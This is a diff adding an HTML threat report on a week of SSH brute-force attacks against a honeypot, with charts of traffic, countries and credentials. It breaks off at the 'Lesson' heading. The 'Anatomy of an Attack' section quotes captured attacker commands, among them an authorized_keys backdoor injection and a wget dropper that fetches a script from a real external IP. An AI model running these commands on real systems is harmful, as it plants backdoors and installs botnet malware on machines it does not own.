@@ -1,0 +1,329 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>SSH Honeypot — Threat Report · May 23–30, 2026</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Archivo:wght@400;600;800;900&family=JetBrains+Mono:wght@400;500;700&display=swap" rel="stylesheet">
+<style>
+:root{
+  --bg:#0a0b0f; --bg2:#101218; --panel:#14161d; --panel2:#1a1d26;
+  --line:#252a36; --txt:#e6e8ee; --dim:#8a90a0; --faint:#5b6270;
+  --red:#ff4d3d; --amber:#ffb020; --cyan:#3fd0e0; --green:#5ee08a; --redglow:rgba(255,77,61,.5);
+  --mono:'JetBrains Mono',ui-monospace,SFMono-Regular,Menlo,Consolas,monospace;
+  --sans:'Archivo',system-ui,-apple-system,Segoe UI,sans-serif;
+}
+*{margin:0;padding:0;box-sizing:border-box}
+html{scroll-behavior:smooth}
+body{background:var(--bg);color:var(--txt);font-family:var(--sans);line-height:1.6;
+  -webkit-font-smoothing:antialiased;overflow-x:hidden}
+body::before{content:"";position:fixed;inset:0;pointer-events:none;z-index:0;
+  background:radial-gradient(900px 500px at 80% -5%,rgba(255,77,61,.13),transparent 60%),
+  radial-gradient(700px 500px at 0% 100%,rgba(63,208,224,.07),transparent 55%);}
+body::after{content:"";position:fixed;inset:0;pointer-events:none;z-index:1;opacity:.035;
+  background-image:repeating-linear-gradient(0deg,#fff 0,#fff 1px,transparent 1px,transparent 3px);}
+.wrap{position:relative;z-index:2;max-width:1080px;margin:0 auto;padding:0 26px}
+.mono{font-family:var(--mono)} .dim{color:var(--dim)} .num{font-family:var(--mono);font-variant-numeric:tabular-nums}
+.hero{min-height:86vh;display:flex;flex-direction:column;justify-content:center;padding:80px 0 50px;position:relative}
+.tag{font-family:var(--mono);font-size:12px;letter-spacing:.32em;text-transform:uppercase;color:var(--red);
+  display:inline-flex;align-items:center;gap:10px;margin-bottom:26px}
+.tag::before{content:"";width:9px;height:9px;border-radius:50%;background:var(--red);box-shadow:0 0 12px var(--redglow);animation:blink 1.6s infinite}
+@keyframes blink{0%,100%{opacity:1}50%{opacity:.25}}
+.hero h1{font-weight:900;font-size:clamp(40px,8vw,90px);line-height:.96;letter-spacing:-.02em;text-transform:uppercase}
+.hero h1 .hl{color:var(--red);text-shadow:0 0 40px var(--redglow)}
+.hero .sub{margin-top:26px;max-width:660px;font-size:18px;color:var(--dim)}
+.hero .sub b{color:var(--txt);font-weight:600}
+.scrolldown{margin-top:46px;font-family:var(--mono);font-size:12px;letter-spacing:.2em;color:var(--faint);text-transform:uppercase}
+section{padding:64px 0;border-top:1px solid var(--line)}
+.eyebrow{font-family:var(--mono);font-size:12px;letter-spacing:.28em;text-transform:uppercase;color:var(--amber);margin-bottom:14px;display:flex;gap:12px;align-items:baseline}
+.eyebrow .idx{color:var(--faint)}
+h2{font-weight:800;font-size:clamp(26px,4vw,40px);line-height:1.06;letter-spacing:-.015em;margin-bottom:18px}
+.lead{font-size:17px;color:var(--dim);max-width:780px;margin-bottom:36px}
+.lead b{color:var(--txt);font-weight:600}
+.stats{display:grid;grid-template-columns:repeat(4,1fr);gap:14px}
+.stat{background:linear-gradient(180deg,var(--panel),var(--bg2));border:1px solid var(--line);border-radius:14px;padding:22px 20px;position:relative;overflow:hidden}
+.stat::after{content:"";position:absolute;left:0;top:0;width:3px;height:100%;background:var(--red)}
+.stat.c::after{background:var(--cyan)} .stat.a::after{background:var(--amber)} .stat.g::after{background:var(--green)}
+.stat .v{font-family:var(--mono);font-weight:700;font-size:clamp(28px,4vw,40px);line-height:1;letter-spacing:-.02em}
+.stat .k{margin-top:10px;font-size:13px;color:var(--dim);text-transform:uppercase;letter-spacing:.06em}
+.stat .note{margin-top:6px;font-size:12px;color:var(--faint)}
+.panel{background:var(--panel);border:1px solid var(--line);border-radius:16px;padding:26px 24px;margin-top:8px}
+.panel h3{font-size:15px;font-weight:600;text-transform:uppercase;letter-spacing:.08em;color:var(--dim);margin-bottom:18px;font-family:var(--mono)}
+.grid2{display:grid;grid-template-columns:1.45fr 1fr;gap:18px;align-items:start}
+.chart{width:100%;height:auto;display:block}
+.grid line{stroke:var(--line)} .axis{fill:var(--faint);font:11px var(--mono)}
+.line{fill:none;stroke:var(--red);stroke-width:2.5;filter:drop-shadow(0 0 6px var(--redglow))}
+.dot{fill:var(--bg);stroke:var(--red);stroke-width:2.5} .dot.partial{stroke:var(--faint)}
+.val{fill:var(--txt);font:600 11px var(--mono)}
+.hbar{fill:var(--cyan);opacity:.55;transition:opacity .2s} .hbar:hover{opacity:1}
+.rowbar{display:grid;grid-template-columns:160px 1fr 64px;gap:12px;align-items:center;margin-bottom:9px;font-size:14px}
+.rb-label{font-family:var(--mono);font-size:13px;color:var(--txt);white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.rb-track{height:9px;background:var(--bg);border-radius:6px;overflow:hidden}
+.rb-fill{height:100%;border-radius:6px;transform-origin:left;animation:grow 1.1s cubic-bezier(.2,.8,.2,1) both}
+@keyframes grow{from{transform:scaleX(0)}to{transform:scaleX(1)}}
+.rb-fill.amber{background:linear-gradient(90deg,#7a4a00,var(--amber))}
+.rb-fill.red{background:linear-gradient(90deg,#6e1d16,var(--red))}
+.rb-fill.cyan{background:linear-gradient(90deg,#15525c,var(--cyan))}
+.rb-fill.green{background:linear-gradient(90deg,#1d5a33,var(--green))}
+.rb-val{font-family:var(--mono);font-size:13px;text-align:right;color:var(--dim);font-variant-numeric:tabular-nums}
+.chain{display:grid;grid-template-columns:repeat(4,1fr);gap:0;margin-top:10px}
+.step{background:var(--panel);border:1px solid var(--line);padding:22px 18px;position:relative}
+.step:first-child{border-radius:14px 0 0 14px} .step:last-child{border-radius:0 14px 14px 0}
+.step:not(:last-child)::after{content:"→";position:absolute;right:-11px;top:50%;transform:translateY(-50%);color:var(--red);font-size:20px;z-index:3;background:var(--bg);padding:0 2px}
+.step .n{font-family:var(--mono);font-size:12px;color:var(--red);letter-spacing:.1em}
+.step h4{font-size:16px;margin:8px 0 8px;font-weight:700}
+.step p{font-size:13px;color:var(--dim)}
+.code{font-family:var(--mono);font-size:12.5px;background:#06070a;border:1px solid var(--line);border-left:3px solid var(--amber);
+  border-radius:8px;padding:14px 16px;margin-top:14px;color:#c9cdd8;overflow-x:auto;white-space:pre;line-height:1.7}
+.code .c-cm{color:var(--green)} .code .c-dg{color:var(--red)} .code .c-key{color:var(--amber)}
+.callout{border:1px solid var(--line);border-left:3px solid var(--cyan);background:var(--panel2);border-radius:10px;padding:18px 20px;margin-top:18px;font-size:14.5px;color:var(--dim)}
+.callout b{color:var(--cyan);font-weight:600}
+.callout.danger{border-left-color:var(--red)} .callout.danger b{color:var(--red)}
+table{width:100%;border-collapse:collapse;font-size:14px;margin-top:6px}
+th{text-align:left;font-family:var(--mono);font-size:11px;letter-spacing:.1em;text-transform:uppercase;color:var(--faint);padding:8px 10px;border-bottom:1px solid var(--line)}
+td{padding:9px 10px;border-bottom:1px solid var(--bg2)} td.num{text-align:right;color:var(--amber)}
+.two{display:grid;grid-template-columns:1fr 1fr;gap:18px}
+.lesson{display:grid;grid-template-columns:repeat(2,1fr);gap:14px;margin-top:8px}
+.lcard{background:var(--panel);border:1px solid var(--line);border-radius:12px;padding:20px}
+.lcard .ico{font-family:var(--mono);color:var(--green);font-size:13px;letter-spacing:.1em;margin-bottom:8px}
+.lcard h4{font-size:16px;margin-bottom:6px} .lcard p{font-size:13.5px;color:var(--dim)}
+footer{border-top:1px solid var(--line);padding:40px 0 70px;color:var(--faint);font-size:12.5px;font-family:var(--mono);line-height:1.9}
+footer b{color:var(--dim)}
+@media(max-width:760px){
+  .stats{grid-template-columns:repeat(2,1fr)} .grid2,.two,.lesson{grid-template-columns:1fr}
+  .chain{grid-template-columns:1fr} .step,.step:first-child,.step:last-child{border-radius:0}
+  .step:not(:last-child)::after{content:"↓";right:50%;top:auto;bottom:-11px;transform:translateX(50%)}
+  .rowbar{grid-template-columns:120px 1fr 52px}
+}
+</style>
+</head>
+<body>
+<div class="wrap">
+
+  <header class="hero">
+    <span class="tag">Live Honeypot · Threat Intelligence</span>
+    <h1>7 days<br>being attacked<br><span class="hl">through SSH.</span></h1>
+    <p class="sub">We exposed a single server to the Internet and made it look like a vulnerable machine. In under a week, <b>675 distinct sources</b> from <b>63 countries</b> tried to take it over — almost none of them operated by a human.</p>
+    <p class="scrolldown">↓ This is what the Internet does to an unprotected server</p>
+  </header>
+
+  <section>
+    <div class="eyebrow"><span class="idx">01</span> The Setup</div>
+    <h2>A trap that logs everything.</h2>
+    <p class="lead">A <b>honeypot</b> is a decoy: a server built to <i>look</i> vulnerable and lure attackers, recording every move without ever granting real access. We ran <b>Cowrie</b> (an SSH honeypot) on a VPS, redirected port 22 to it, and deliberately configured weak credentials — to let attackers "in" and watch what they'd do next. Everything that follows is real data collected between <b>May 23 and May 30, 2026</b>.</p>
+    <div class="stats">
+      <div class="stat"><div class="v">12,045</div><div class="k">Connections</div><div class="note">unique sessions logged</div></div>
+      <div class="stat a"><div class="v">11,873</div><div class="k">Login attempts</div><div class="note">brute-force attacks</div></div>
+      <div class="stat c"><div class="v">675</div><div class="k">Distinct sources</div><div class="note">across 63 countries</div></div>
+      <div class="stat g"><div class="v">1.3s</div><div class="k">Median session</div><div class="note">automation, not humans</div></div>
+    </div>
+  </section>
+
+  <section>
+    <div class="eyebrow"><span class="idx">02</span> Volume &amp; Cadence</div>
+    <h2>It never stops. Not even at 3 a.m.</h2>
+    <p class="lead">The server was never advertised anywhere — a public IP was enough. Internet-wide scanners find it within <b>minutes</b>. Volume grew as more botnets catalogued it, and the attacks spread across <b>all 24 hours of the day</b>: there are no people on the other side, only machines.</p>
+    <div class="grid2">
+      <div class="panel"><h3>Connections per day</h3><svg viewBox="0 0 760 300" class="chart" preserveAspectRatio="xMidYMid meet">
+<defs><linearGradient id="ag" x1="0" y1="0" x2="0" y2="1">
+<stop offset="0" stop-color="#ff5b4a" stop-opacity="0.42"/><stop offset="1" stop-color="#ff5b4a" stop-opacity="0"/></linearGradient></defs>
+<line x1="46" y1="260.0" x2="744" y2="260.0" class="grid"/><text x="38" y="264.0" class="axis" text-anchor="end">0</text><line x1="46" y1="202.5" x2="744" y2="202.5" class="grid"/><text x="38" y="206.5" class="axis" text-anchor="end">903</text><line x1="46" y1="145.0" x2="744" y2="145.0" class="grid"/><text x="38" y="149.0" class="axis" text-anchor="end">1807</text><line x1="46" y1="87.5" x2="744" y2="87.5" class="grid"/><text x="38" y="91.5" class="axis" text-anchor="end">2711</text><line x1="46" y1="30.0" x2="744" y2="30.0" class="grid"/><text x="38" y="34.0" class="axis" text-anchor="end">3615</text><polygon points="46,260 46.0,255.3 145.7,183.2 245.4,210.9 345.1,201.8 444.9,150.8 544.6,30.0 644.3,55.2 744.0,226.4 744.0,260" fill="url(#ag)"/><polyline points="46.0,255.3 145.7,183.2 245.4,210.9 345.1,201.8 444.9,150.8 544.6,30.0 644.3,55.2 744.0,226.4" class="line"/><circle cx="46.0" cy="255.3" r="4" class="dot partial"><title>23/05: 74</title></circle><text x="46.0" y="243.3" class="val" text-anchor="middle">74</text><circle cx="145.7" cy="183.2" r="4" class="dot"><title>24/05: 1207</title></circle><text x="145.7" y="171.2" class="val" text-anchor="middle">1207</text><circle cx="245.4" cy="210.9" r="4" class="dot"><title>25/05: 771</title></circle><text x="245.4" y="198.9" class="val" text-anchor="middle">771</text><circle cx="345.1" cy="201.8" r="4" class="dot"><title>26/05: 915</title></circle><text x="345.1" y="189.8" class="val" text-anchor="middle">915</text><circle cx="444.9" cy="150.8" r="4" class="dot"><title>27/05: 1716</title></circle><text x="444.9" y="138.8" class="val" text-anchor="middle">1716</text><circle cx="544.6" cy="30.0" r="4" class="dot"><title>28/05: 3615</title></circle><text x="544.6" y="18.0" class="val" text-anchor="middle">3615</text><circle cx="644.3" cy="55.2" r="4" class="dot"><title>29/05: 3219</title></circle><text x="644.3" y="43.2" class="val" text-anchor="middle">3219</text><circle cx="744.0" cy="226.4" r="4" class="dot partial"><title>30/05: 528</title></circle><text x="744.0" y="214.4" class="val" text-anchor="middle">528</text><text x="46.0" y="280.0" class="axis" text-anchor="middle">23/05</text><text x="145.7" y="280.0" class="axis" text-anchor="middle">24/05</text><text x="245.4" y="280.0" class="axis" text-anchor="middle">25/05</text><text x="345.1" y="280.0" class="axis" text-anchor="middle">26/05</text><text x="444.9" y="280.0" class="axis" text-anchor="middle">27/05</text><text x="544.6" y="280.0" class="axis" text-anchor="middle">28/05</text><text x="644.3" y="280.0" class="axis" text-anchor="middle">29/05</text><text x="744.0" y="280.0" class="axis" text-anchor="middle">30/05</text></svg><p class="note dim" style="font-size:12px;margin-top:8px">May 23 &amp; May 30 are partial days (startup and live-log snapshot).</p></div>
+      <div class="panel"><h3>Distribution by hour (UTC)</h3><svg viewBox="0 0 760 210" class="chart" preserveAspectRatio="xMidYMid meet"><rect x="31.0" y="131.8" width="28.0" height="52.2" class="hbar"><title>00h: 351</title></rect><text x="45.0" y="202" class="axis" text-anchor="middle">00</text><rect x="61.0" y="132.5" width="28.0" height="51.5" class="hbar"><title>01h: 346</title></rect><rect x="91.0" y="160.1" width="28.0" height="23.9" class="hbar"><title>02h: 161</title></rect><rect x="121.0" y="158.3" width="28.0" height="25.7" class="hbar"><title>03h: 173</title></rect><text x="135.0" y="202" class="axis" text-anchor="middle">03</text><rect x="151.0" y="136.3" width="28.0" height="47.7" class="hbar"><title>04h: 321</title></rect><rect x="181.0" y="133.3" width="28.0" height="50.7" class="hbar"><title>05h: 341</title></rect><rect x="211.0" y="124.2" width="28.0" height="59.8" class="hbar"><title>06h: 402</title></rect><text x="225.0" y="202" class="axis" text-anchor="middle">06</text><rect x="241.0" y="93.1" width="28.0" height="90.9" class="hbar"><title>07h: 611</title></rect><rect x="271.0" y="130.3" width="28.0" height="53.7" class="hbar"><title>08h: 361</title></rect><rect x="301.0" y="110.8" width="28.0" height="73.2" class="hbar"><title>09h: 492</title></rect><text x="315.0" y="202" class="axis" text-anchor="middle">09</text><rect x="331.0" y="97.9" width="28.0" height="86.1" class="hbar"><title>10h: 579</title></rect><rect x="361.0" y="155.1" width="28.0" height="28.9" class="hbar"><title>11h: 194</title></rect><rect x="391.0" y="112.2" width="28.0" height="71.8" class="hbar"><title>12h: 483</title></rect><text x="405.0" y="202" class="axis" text-anchor="middle">12</text><rect x="421.0" y="24.9" width="28.0" height="159.1" class="hbar"><title>13h: 1070</title></rect><rect x="451.0" y="42.1" width="28.0" height="141.9" class="hbar"><title>14h: 954</title></rect><rect x="481.0" y="157.1" width="28.0" height="26.9" class="hbar"><title>15h: 181</title></rect><text x="495.0" y="202" class="axis" text-anchor="middle">15</text><rect x="511.0" y="149.2" width="28.0" height="34.8" class="hbar"><title>16h: 234</title></rect><rect x="541.0" y="154.0" width="28.0" height="30.0" class="hbar"><title>17h: 202</title></rect><rect x="571.0" y="137.9" width="28.0" height="46.1" class="hbar"><title>18h: 310</title></rect><text x="585.0" y="202" class="axis" text-anchor="middle">18</text><rect x="601.0" y="63.4" width="28.0" height="120.6" class="hbar"><title>19h: 811</title></rect><rect x="631.0" y="14.0" width="28.0" height="170.0" class="hbar"><title>20h: 1143</title></rect><rect x="661.0" y="84.5" width="28.0" height="99.5" class="hbar"><title>21h: 669</title></rect><text x="675.0" y="202" class="axis" text-anchor="middle">21</text><rect x="691.0" y="97.3" width="28.0" height="86.7" class="hbar"><title>22h: 583</title></rect><rect x="721.0" y="24.4" width="28.0" height="159.6" class="hbar"><title>23h: 1073</title></rect></svg><p class="note dim" style="font-size:12px;margin-top:8px">Constant 24/7 activity — the signature of automated global scanning.</p></div>
+    </div>
+  </section>
+
+  <section>
+    <div class="eyebrow"><span class="idx">03</span> Who's Knocking</div>
+    <h2>97% aren't even people.</h2>
+    <p class="lead">Every SSH client announces its identity. Cross-referencing those signatures, <b>97% of connections</b> come from automation libraries and scanners — <b>Go</b>, <b>libssh</b>, <b>Paramiko</b> (Python), <b>ZGrab</b>, <b>Nmap</b>. These are botnets sweeping the entire Internet on loop, not attackers typing commands.</p>
+    <div class="panel"><h3>SSH client by connection count</h3><div class="rowbar"><div class="rb-label">Go (bot)</div>
+<div class="rb-track"><div class="rb-fill cyan" style="width:100.0%"></div></div>
+<div class="rb-val">7276</div></div><div class="rowbar"><div class="rb-label">libssh</div>
+<div class="rb-track"><div class="rb-fill cyan" style="width:50.7%"></div></div>
+<div class="rb-val">3689</div></div><div class="rowbar"><div class="rb-label">AsyncSSH</div>
+<div class="rb-track"><div class="rb-fill cyan" style="width:3.4%"></div></div>
+<div class="rb-val">251</div></div><div class="rowbar"><div class="rb-label">PuTTY</div>
+<div class="rb-track"><div class="rb-fill cyan" style="width:3.0%"></div></div>
+<div class="rb-val">219</div></div><div class="rowbar"><div class="rb-label">libssh2</div>
+<div class="rb-track"><div class="rb-fill cyan" style="width:1.3%"></div></div>
+<div class="rb-val">93</div></div><div class="rowbar"><div class="rb-label">Outro</div>
+<div class="rb-track"><div class="rb-fill cyan" style="width:1.3%"></div></div>
+<div class="rb-val">93</div></div><div class="rowbar"><div class="rb-label">OpenSSH</div>
+<div class="rb-track"><div class="rb-fill cyan" style="width:0.7%"></div></div>
+<div class="rb-val">54</div></div><div class="rowbar"><div class="rb-label">Paramiko (Python)</div>
+<div class="rb-track"><div class="rb-fill cyan" style="width:0.4%"></div></div>
+<div class="rb-val">31</div></div><div class="rowbar"><div class="rb-label">Nmap</div>
+<div class="rb-track"><div class="rb-fill cyan" style="width:0.4%"></div></div>
+<div class="rb-val">29</div></div></div>
+    <div class="callout"><b>Why it matters:</b> this scale is only possible because it's automated. A human could never test 12,000 servers a week — a botnet of thousands of infected machines does that before breakfast.</div>
+  </section>
+
+  <section>
+    <div class="eyebrow"><span class="idx">04</span> Where They Come From</div>
+    <h2>The whole world, at the door.</h2>
+    <p class="lead">Connections arrived from <b>63 countries</b>. But a caveat: these numbers reflect the <b>registered location of the IP</b> — almost always data centers, compromised VPSs and proxies. <b>It is not the attacker's true origin.</b> An operator in country X rents machines in country Y to attack from them. The chart below shows the infrastructure used, not the culprits.</p>
+    <div class="grid2">
+      <div class="panel"><h3>Top countries by connection volume</h3><div class="rowbar"><div class="rb-label">United States</div>
+<div class="rb-track"><div class="rb-fill amber" style="width:100.0%"></div></div>
+<div class="rb-val">2023</div></div><div class="rowbar"><div class="rb-label">Germany</div>
+<div class="rb-track"><div class="rb-fill amber" style="width:58.8%"></div></div>
+<div class="rb-val">1190</div></div><div class="rowbar"><div class="rb-label">Vietnam</div>
+<div class="rb-track"><div class="rb-fill amber" style="width:16.8%"></div></div>
+<div class="rb-val">340</div></div><div class="rowbar"><div class="rb-label">Republic of Korea</div>
+<div class="rb-track"><div class="rb-fill amber" style="width:16.7%"></div></div>
+<div class="rb-val">337</div></div><div class="rowbar"><div class="rb-label">China</div>
+<div class="rb-track"><div class="rb-fill amber" style="width:13.0%"></div></div>
+<div class="rb-val">262</div></div><div class="rowbar"><div class="rb-label">Japan</div>
+<div class="rb-track"><div class="rb-fill amber" style="width:12.0%"></div></div>
+<div class="rb-val">243</div></div><div class="rowbar"><div class="rb-label">Chile</div>
+<div class="rb-track"><div class="rb-fill amber" style="width:11.2%"></div></div>
+<div class="rb-val">226</div></div><div class="rowbar"><div class="rb-label">Canada</div>
+<div class="rb-track"><div class="rb-fill amber" style="width:10.8%"></div></div>
+<div class="rb-val">218</div></div><div class="rowbar"><div class="rb-label">Russia</div>
+<div class="rb-track"><div class="rb-fill amber" style="width:10.6%"></div></div>
+<div class="rb-val">214</div></div><div class="rowbar"><div class="rb-label">Brazil</div>
+<div class="rb-track"><div class="rb-fill amber" style="width:9.3%"></div></div>
+<div class="rb-val">189</div></div></div>
+      <div class="panel"><h3>Most aggressive sources (masked IP)</h3>
+        <table><thead><tr><th>Source</th><th>Country (IP)</th><th>Conns</th></tr></thead><tbody><tr><td class="mono dim">176.65.x.x</td><td>Netherlands</td><td class="mono num">800</td></tr><tr><td class="mono dim">45.156.x.x</td><td>Netherlands</td><td class="mono num">800</td></tr><tr><td class="mono dim">45.153.x.x</td><td>Netherlands</td><td class="mono num">800</td></tr><tr><td class="mono dim">45.156.x.x</td><td>Netherlands</td><td class="mono num">800</td></tr><tr><td class="mono dim">160.187.x.x</td><td>Vietnam</td><td class="mono num">764</td></tr><tr><td class="mono dim">45.156.x.x</td><td>Netherlands</td><td class="mono num">686</td></tr><tr><td class="mono dim">45.148.x.x</td><td>Andorra</td><td class="mono num">492</td></tr><tr><td class="mono dim">47.84.x.x</td><td>United States</td><td class="mono num">382</td></tr><tr><td class="mono dim">47.86.x.x</td><td>United States</td><td class="mono num">377</td></tr><tr><td class="mono dim">194.59.x.x</td><td>Germany</td><td class="mono num">164</td></tr></tbody></table>
+      </div>
+    </div>
+    <div class="callout"><b>Privacy note (GDPR):</b> all IPs are masked (first two octets only). Geolocation is approximate, based on an offline database, and identifies the IP's network — not a person.</div>
+  </section>
+
+  <section>
+    <div class="eyebrow"><span class="idx">05</span> The House Keys</div>
+    <h2>"123456" still opens doors.</h2>
+    <p class="lead">There were <b>11,873 login attempts</b>. Attackers don't guess — they use huge dictionaries of the same weak, reused credentials seen worldwide. The #1 target is always <b>root</b>. With our deliberately weak credentials, <b>28.9%</b> of attempts "got in" (3,427 logins) — exactly what would happen to a real, misconfigured server.</p>
+    <div class="two">
+      <div class="panel"><h3>Most-attempted usernames</h3><div class="rowbar"><div class="rb-label">root</div>
+<div class="rb-track"><div class="rb-fill red" style="width:100.0%"></div></div>
+<div class="rb-val">3489</div></div><div class="rowbar"><div class="rb-label">345gs5662d34</div>
+<div class="rb-track"><div class="rb-fill red" style="width:23.4%"></div></div>
+<div class="rb-val">817</div></div><div class="rowbar"><div class="rb-label">admin</div>
+<div class="rb-track"><div class="rb-fill red" style="width:18.7%"></div></div>
+<div class="rb-val">653</div></div><div class="rowbar"><div class="rb-label">user</div>
+<div class="rb-track"><div class="rb-fill red" style="width:14.2%"></div></div>
+<div class="rb-val">494</div></div><div class="rowbar"><div class="rb-label">ubuntu</div>
+<div class="rb-track"><div class="rb-fill red" style="width:9.3%"></div></div>
+<div class="rb-val">325</div></div><div class="rowbar"><div class="rb-label">sol</div>
+<div class="rb-track"><div class="rb-fill red" style="width:4.3%"></div></div>
+<div class="rb-val">150</div></div><div class="rowbar"><div class="rb-label">test</div>
+<div class="rb-track"><div class="rb-fill red" style="width:4.1%"></div></div>
+<div class="rb-val">143</div></div><div class="rowbar"><div class="rb-label">deploy</div>
+<div class="rb-track"><div class="rb-fill red" style="width:3.9%"></div></div>
+<div class="rb-val">136</div></div></div>
+      <div class="panel"><h3>Most-attempted passwords</h3><div class="rowbar"><div class="rb-label">3245gs5662d34</div>
+<div class="rb-track"><div class="rb-fill red" style="width:100.0%"></div></div>
+<div class="rb-val">822</div></div><div class="rowbar"><div class="rb-label">345gs5662d34</div>
+<div class="rb-track"><div class="rb-fill red" style="width:99.4%"></div></div>
+<div class="rb-val">817</div></div><div class="rowbar"><div class="rb-label">123456</div>
+<div class="rb-track"><div class="rb-fill red" style="width:93.2%"></div></div>
+<div class="rb-val">766</div></div><div class="rowbar"><div class="rb-label">123</div>
+<div class="rb-track"><div class="rb-fill red" style="width:38.0%"></div></div>
+<div class="rb-val">312</div></div><div class="rowbar"><div class="rb-label">1234</div>
+<div class="rb-track"><div class="rb-fill red" style="width:30.0%"></div></div>
+<div class="rb-val">247</div></div><div class="rowbar"><div class="rb-label">password</div>
+<div class="rb-track"><div class="rb-fill red" style="width:23.2%"></div></div>
+<div class="rb-val">191</div></div><div class="rowbar"><div class="rb-label">1</div>
+<div class="rb-track"><div class="rb-fill red" style="width:23.1%"></div></div>
+<div class="rb-val">190</div></div><div class="rowbar"><div class="rb-label">12345678</div>
+<div class="rb-track"><div class="rb-fill red" style="width:19.1%"></div></div>
+<div class="rb-val">157</div></div></div>
+    </div>
+    <div class="panel" style="margin-top:18px"><h3>Username / password combinations</h3><div class="rowbar"><div class="rb-label">root / 3245gs5662d34</div>
+<div class="rb-track"><div class="rb-fill amber" style="width:100.0%"></div></div>
+<div class="rb-val">822</div></div><div class="rowbar"><div class="rb-label">345gs5662d34 / 345gs5662d34</div>
+<div class="rb-track"><div class="rb-fill amber" style="width:99.4%"></div></div>
+<div class="rb-val">817</div></div><div class="rowbar"><div class="rb-label">root / r</div>
+<div class="rb-track"><div class="rb-fill amber" style="width:12.3%"></div></div>
+<div class="rb-val">101</div></div><div class="rowbar"><div class="rb-label">admin / fjbdfdjkdsfs541544</div>
+<div class="rb-track"><div class="rb-fill amber" style="width:9.2%"></div></div>
+<div class="rb-val">76</div></div><div class="rowbar"><div class="rb-label">root / admin</div>
+<div class="rb-track"><div class="rb-fill amber" style="width:8.3%"></div></div>
+<div class="rb-val">68</div></div><div class="rowbar"><div class="rb-label">admin / admin</div>
+<div class="rb-track"><div class="rb-fill amber" style="width:6.6%"></div></div>
+<div class="rb-val">54</div></div><div class="rowbar"><div class="rb-label">root / root</div>
+<div class="rb-track"><div class="rb-fill amber" style="width:5.6%"></div></div>
+<div class="rb-val">46</div></div><div class="rowbar"><div class="rb-label">ubuntu / ubuntu</div>
+<div class="rb-track"><div class="rb-fill amber" style="width:4.3%"></div></div>
+<div class="rb-val">35</div></div></div>
+    <div class="callout danger"><b>Curiosity:</b> the credential <span class="mono">345gs5662d34 / 3245gs5662d34</span> shows up hundreds of times but <b>never runs a single command</b>. It's a known signature of bots performing <i>honeypot detection</i> — a random password that would always fail on a real server; if it "works," the bot knows it's facing a trap.</div>
+  </section>
+
+  <section>
+    <div class="eyebrow"><span class="idx">06</span> Anatomy of an Attack</div>
+    <h2>What they do once they're "in".</h2>
+    <p class="lead">Of those that passed the login, <b>321 sources</b> executed <b>3,482 commands</b>. The pattern repeats with industrial precision — always the same sequence, because it's a script. Here's the attack chain we saw most often:</p>
+    <div class="chain">
+      <div class="step"><div class="n">PHASE 01</div><h4>Reconnaissance</h4><p>Identify the system and architecture (x86? ARM?) to pick the right payload.</p></div>
+      <div class="step"><div class="n">PHASE 02</div><h4>Persistence</h4><p>Wipe the existing <span class="mono">.ssh</span> and inject their own public key — a permanent backdoor.</p></div>
+      <div class="step"><div class="n">PHASE 03</div><h4>Payload</h4><p>Download and execute a malicious binary (DDoS loader / crypto miner).</p></div>
+      <div class="step"><div class="n">PHASE 04</div><h4>Turf War</h4><p>Kill rival miners and lock out competitors to own the machine alone.</p></div>
+    </div>
+    <div class="code"><span class="c-cm"># PHASE 01 — system fingerprint (seen 1254x)</span>
+uname -s -v -n -r -m
+
+<span class="c-cm"># PHASE 02 — "mdrfckr" SSH backdoor (seen 837x) — Outlaw/Dota campaign</span>
+cd ~; <span class="c-key">chattr -ia .ssh</span>; lockr -ia .ssh
+rm -rf .ssh &amp;&amp; mkdir .ssh &amp;&amp; echo <span class="c-dg">"ssh-rsa AAAAB3Nz...mdrfckr"</span> &gt;&gt; .ssh/authorized_keys
+
+<span class="c-cm"># PHASE 03 — botnet dropper</span>
+wget <span class="c-dg">http://45.81.234.64/10Gbins.sh</span>; sh setup.sh
+
+<span class="c-cm"># PHASE 04 — wipe out competing malware</span>
+rm -rf /tmp/secure.sh; <span class="c-dg">pkill -9</span> secure.sh; echo &gt; /etc/hosts.deny</div>
+    <div class="callout danger"><b>Translation:</b> within seconds, a compromised server stops being yours. It gains an access key you don't control, starts mining crypto or joining DDoS attacks against third parties — and the attacker even "cleans" the house of other intruders so they don't share your resources.</div>
+    <div class="panel" style="margin-top:18px"><h3>Most-executed utilities (by frequency)</h3><div class="rowbar"><div class="rb-label">cd</div>
+<div class="rb-track"><div class="rb-fill green" style="width:100.0%"></div></div>
+<div class="rb-val">2520</div></div><div class="rowbar"><div class="rb-label">uname</div>
+<div class="rb-track"><div class="rb-fill green" style="width:54.2%"></div></div>
+<div class="rb-val">1366</div></div><div class="rowbar"><div class="rb-label">echo</div>
+<div class="rb-track"><div class="rb-fill green" style="width:36.5%"></div></div>
+<div class="rb-val">920</div></div><div class="rowbar"><div class="rb-label">rm</div>
+<div class="rb-track"><div class="rb-fill green" style="width:35.0%"></div></div>
+<div class="rb-val">882</div></div><div class="rowbar"><div class="rb-label">chmod</div>
+<div class="rb-track"><div class="rb-fill green" style="width:34.4%"></div></div>
+<div class="rb-val">868</div></div><div class="rowbar"><div class="rb-label">chattr</div>
+<div class="rb-track"><div class="rb-fill green" style="width:34.2%"></div></div>
+<div class="rb-val">862</div></div><div class="rowbar"><div class="rb-label">mkdir</div>
+<div class="rb-track"><div class="rb-fill green" style="width:33.7%"></div></div>
+<div class="rb-val">848</div></div><div class="rowbar"><div class="rb-label">lockr</div>
+<div class="rb-track"><div class="rb-fill green" style="width:33.3%"></div></div>
+<div class="rb-val">840</div></div><div class="rowbar"><div class="rb-label">grep</div>
+<div class="rb-track"><div class="rb-fill green" style="width:4.3%"></div></div>
+<div class="rb-val">108</div></div><div class="rowbar"><div class="rb-label">head</div>
+<div class="rb-track"><div class="rb-fill green" style="width:2.8%"></div></div>
+<div class="rb-val">70</div></div><div class="rowbar"><div class="rb-label">cat</div>
+<div class="rb-track"><div class="rb-fill green" style="width:2.2%"></div></div>
+<div class="rb-val">55</div></div><div class="rowbar"><div class="rb-label">pkill</div>
+<div class="rb-track"><div class="rb-fill green" style="width:1.3%"></div></div>
+<div class="rb-val">34</div></div></div>
+  </section>
+
+  <section>
+    <div class="eyebrow"><span class="idx">07</span> The Lesson</div>
